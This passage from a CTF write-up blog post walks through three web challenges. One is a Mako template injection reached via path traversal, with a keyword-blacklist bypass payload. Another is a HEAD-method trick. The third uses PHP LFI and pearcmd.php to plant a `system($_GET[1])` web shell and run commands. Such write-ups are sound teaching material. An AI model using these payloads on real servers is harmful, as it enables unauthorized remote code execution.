+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> __name__ <span style="color:#f92672">==</span> <span style="color:#e6db74">&#34;__main__&#34;</span>:
+</span></span><span style="display:flex;"><span>    app<span style="color:#f92672">.</span>run(host<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;0.0.0.0&#34;</span>, port<span style="color:#f92672">=</span><span style="color:#ae81ff">5000</span>)
+</span></span></code></pre></div><p>we can see the endpoint clearly <code>@app.route(“/admin/profile”)</code></p>
+<p>and we see the system directory
+http://167.99.34.2:5008/jokes?joke=../../../../../../system/app.py</p>
+<p>we got it without rendering
+Joke</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#e6db74">&#34;&#34;&#34;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Admin Profile Preview Module
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">This module handles admin profile previews with Mako templates.
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Security: Input validation applied before template rendering.
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Note: Some dangerous functions are filtered for security.
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">&#34;&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> flask <span style="color:#f92672">import</span> request, Response
+</span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> mako.template <span style="color:#f92672">import</span> Template
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">render_profile</span>(name):
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&#34;&#34;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    Renders admin profile using Mako template engine.
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    Security measures:
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    - Input sanitization applied
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    - Blacklist filter for dangerous keywords
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    - Direct template rendering (fast performance)
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    Known filtered terms include things like:
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    - System-level operations
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    - Code evaluation functions
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    - Module import mechanisms
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    - Process execution calls
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    &#34;&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e"># Security filter applied here</span>
+</span></span><span style="display:flex;"><span>    lowered <span style="color:#f92672">=</span> name<span style="color:#f92672">.</span>lower()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e"># Filter implementation (exact terms not shown for security)</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e"># ... blacklist checking logic ...</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    template <span style="color:#f92672">=</span> Template(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;Admin ProfileWelcome, </span><span style="color:#e6db74">{</span>name<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> template<span style="color:#f92672">.</span>render()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Exposed endpoint:</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># GET /admin/profile?name=</span>
+</span></span></code></pre></div><p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/7.png"></p>
+<p>hmmmmmmmmmmm wb 7*7
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/8.png"></p>
+<p>in the code we see
+BLACKLIST = [“os”, “system”, “eval”, “popen”, “subprocess”]
+we should escape it
+we can construct strings to avoid matching the blacklist
+<code>__import__(‘o’ + ‘s’)</code>
+<code>${__import__('o'+'s').__dict__['pop'+'en']('ls -la /').read()}</code>
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/9.png"></p>
+<p><code>${__import__('o'+'s').__dict__['pop'+'en']('/readflagbinary').read()}</code>
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/10.png"></p>
+<p>finally CATF{Mak0_LF1_2_SSTI_Adm1n_J0k3s_Pwn3d_9f4e2b7c}</p>
+<h2 id="headache--its-all-about-the-challenge-name">Headache — it’s all about the challenge name<a hidden class="anchor" aria-hidden="true" href="#headache--its-all-about-the-challenge-name">#</a></h2>
+<p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/11.png"></p>
+<p>we have two endpoints Get Flag and Admin Portal</p>
+<p>get flag
+http://167.99.34.2:5000/api/flag</p>
+<p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/12.png"></p>
+<p>back to admin portal
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/13.png"></p>
+<p>whatever i try it gives Invalid session context.
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/14.png"></p>
+<p>back again to get flag
+i used burp suite to see the request
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/15.png"></p>
+<p>lets see options</p>
+<p>head ????? like headache?????? okayyy
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/16.png"></p>
+<p>CATF{M4Yb3_Us1ng_y0ur_H34D_1S_us3full}</p>
+<h2 id="i-love-php--not-really">I love PHP — not really<a hidden class="anchor" aria-hidden="true" href="#i-love-php--not-really">#</a></h2>
+<p>PHP is a weird way to spell RCE</p>
+<p>a good hint
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/17.png"></p>
+<p>it clearly show that there a parameter named file and take file:// LFI
+http://167.99.34.2:8888/?file=file:///etc/passwd</p>
+<p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/18.png"></p>
+<p>lets show flag now
+http://167.99.34.2:8888/?file=file:///flag.php
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/19.png"></p>
+<p>i tried to show the web file it self
+http://167.99.34.2:8888/?file=file:///var/www/html/index.php
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/20.png"></p>
+<p>i keep trying some files but it keeps gimme warning
+did u know we can get RCE from LFI using pearcmd.php file ?
+/usr/local/lib/php/pearcmd.php</p>
+<p><code>?file=/path/to/pearcmd.php&amp;+config-create+/&lt;?=system($_GET[1]);?&gt;+/tmp/anyname.php</code>
+i try this
+http://167.99.34.2:8888/?+config-create+/&amp;file=file:///usr/local/lib/php/pearcmd.php&amp;/<!-- raw HTML omitted -->+/tmp/tyler.php
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/21.png"></p>
+<p>it successfully created the file buuuuut
+<code>/%3C?=system($_GET[1]);?%3E/</code>
+its url decoded so we can’t run the commands
+lets try send it through burp suite</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#a6e22e">GET</span> /?+config-create+/&amp;file=file:///usr/local/lib/php/pearcmd.php&amp;/&lt;?=system($_GET[1]);?&gt;+/tmp/ox7yl3r.php <span style="color:#66d9ef">HTTP</span><span style="color:#f92672">/</span><span style="color:#ae81ff">1.1</span>
+</span></span><span style="display:flex;"><span>Host<span style="color:#f92672">:</span> <span style="color:#ae81ff">167.99.34.2:8888</span>
+</span></span><span style="display:flex;"><span>Upgrade-Insecure-Requests<span style="color:#f92672">:</span> <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>User-Agent<span style="color:#f92672">:</span> <span style="color:#ae81ff">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36</span>
+</span></span><span style="display:flex;"><span>Accept<span style="color:#f92672">:</span> <span style="color:#ae81ff">text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8</span>
+</span></span><span style="display:flex;"><span>Sec-GPC<span style="color:#f92672">:</span> <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>Accept-Language<span style="color:#f92672">:</span> <span style="color:#ae81ff">en-US,en;q=0.9</span>
+</span></span><span style="display:flex;"><span>Accept-Encoding<span style="color:#f92672">:</span> <span style="color:#ae81ff">gzip, deflate, br</span>
+</span></span><span style="display:flex;"><span>Connection<span style="color:#f92672">:</span> <span style="color:#ae81ff">keep-alive</span>
+</span></span></code></pre></div><p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/22.png"></p>
+<p>see it went right
+<code>&lt;?=system($_GET[1]);?&gt;</code>
+lets open the file we created
+http://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/23.png"></p>
+<p>it asked for the second parameter 1 in the <code>&lt;?=system($_GET[1]);?&gt;</code>
+http://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php&amp;1=id
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/24.png"></p>
+<p>okay we got there
+lets see what in the root dir
+http://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php&amp;1=ls+-la+/
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/25.png"></p>
+<p>/readflag</p>
+<p>http://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php&amp;1=/readflag
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/26.png"></p>
+<p>CATF{TH3_M05T_TH1NG_1_L0V3_AB0UT_PHP_15_TH4T_H0W3V3R_SM4LL_TH3_C0D3_15_Y0U_C4N_ALW4Y5_G3T_4N_RCE}</p>
+<pre tabindex="0"><code></code></pre>
+
+  </div>
+
+  <footer class="post-footer">
+    <ul class="post-tags">
+      <li><a href="http://localhost:1313/tags/ctf/">CTF</a></li>
+      <li><a href="http://localhost:1313/tags/web-exploitation/">Web Exploitation</a></li>
+      <li><a href="http://localhost:1313/tags/lfi/">LFI</a></li>
+      <li><a href="http://localhost:1313/tags/ssti/">SSTI</a></li>
+      <li><a href="http://localhost:1313/tags/rce/">RCE</a></li>
+      <li><a href="http://localhost:1313/tags/php/">PHP</a></li>
+      <li><a href="http://localhost:1313/tags/mako/">Mako</a></li>
+    </ul>
+
+  </footer>
+</article>
+    </main>
+    
+<footer class="footer">
+        <span>&copy; 2026 <a href="http://localhost:1313/">MrDurdenEG</a></span> · 
+
+    
+    
+    <span>
+        Powered by
+        <a href="https://gohugo.io/?utm_source=papermod" rel="noopener" target="_blank">Hugo</a> &
+        <a href="https://github.com/adityatelange/hugo-PaperMod/" rel="noopener" target="_blank">PaperMod</a>
+    </span>
+</footer>
+<a href="#top" id="top-link" class="top-link hidden" aria-label="go to top" title="Go to Top (Alt + G)" accesskey="g">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevrons-up">
+        <polyline points="17 11 12 6 7 11"></polyline>
+        <polyline points="17 18 12 13 7 18"></polyline>
+    </svg>
+</a>
+
+<script>
+    let menu = document.getElementById('menu');
+    if (menu) {
+        
+        const scrollPosition = localStorage.getItem("menu-scroll-position");
+        if (scrollPosition) {
+            menu.scrollLeft = parseInt(scrollPosition, 10);
+        }
+        
+        menu.onscroll = function () {
+            localStorage.setItem("menu-scroll-position", menu.scrollLeft);
+        }
+    }
+
+    document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+        anchor.addEventListener("click", function (e) {
+            e.preventDefault();
+            var id = this.getAttribute("href").substr(1);
+            if (!window.matchMedia('(prefers-reduced-motion: reduce)').matches) {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView({
+                    behavior: "smooth"
+                });
+            } else {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView();
+            }
+            if (id === "top") {
+                history.replaceState(null, null, " ");
+            } else {
+                history.pushState(null, null, `#${id}`);
+            }
+        });
+    });
+
+</script>
+<script>
+    var toplink = document.getElementById("top-link");
+    window.onscroll = function () {
+        const scrollThreshold = window.innerHeight;
+        if (document.body.scrollTop > scrollThreshold || document.documentElement.scrollTop > scrollThreshold) {
+            toplink.classList.remove("hidden");
+        } else {
+            toplink.classList.add("hidden");
+        }
+    };
+
+</script>
+<script>
+    document.getElementById("theme-toggle").addEventListener("click", () => {
+        const html = document.querySelector("html");
+        if (html.dataset.theme === "dark") {
+            html.dataset.theme = 'light';
+            localStorage.setItem("pref-theme", 'light');
+        } else {
+            html.dataset.theme = 'dark';
+            localStorage.setItem("pref-theme", 'dark');
+        }
+    })
+
+</script>
+<script>
+    document.querySelectorAll('pre > code').forEach((codeblock) => {
+        const container = codeblock.parentNode.parentNode;
+
+        const copybutton = document.createElement('button');
+        copybutton.classList.add('copy-code');
+        copybutton.innerHTML = 'copy';
+
+        function copyingDone() {
+            copybutton.innerHTML = 'copied!';
+            setTimeout(() => {
+                copybutton.innerHTML = 'copy';
+            }, 2000);
+        }
+
+        copybutton.addEventListener('click', (cb) => {
+            if ('clipboard' in navigator) {
+                navigator.clipboard.writeText(codeblock.textContent);
+                copyingDone();
+                return;
+            }
+
+            const range = document.createRange();
+            range.selectNodeContents(codeblock);
+            const selection = window.getSelection();
+            selection.removeAllRanges();
+            selection.addRange(range);
+            try {
+                document.execCommand('copy');
+                copyingDone();
+            } catch (e) { };
+            selection.removeRange(range);
+        });
+
+        if (container.classList.contains("highlight")) {
+            container.appendChild(copybutton);
+        } else if (container.parentNode.firstChild == container) {
+            
+        } else if (codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.nodeName == "TABLE") {
+            
+            codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.appendChild(copybutton);
+        } else {
+            
+            codeblock.parentNode.appendChild(copybutton);
+        }
+    });
+</script>
+</body>
+
+</html>
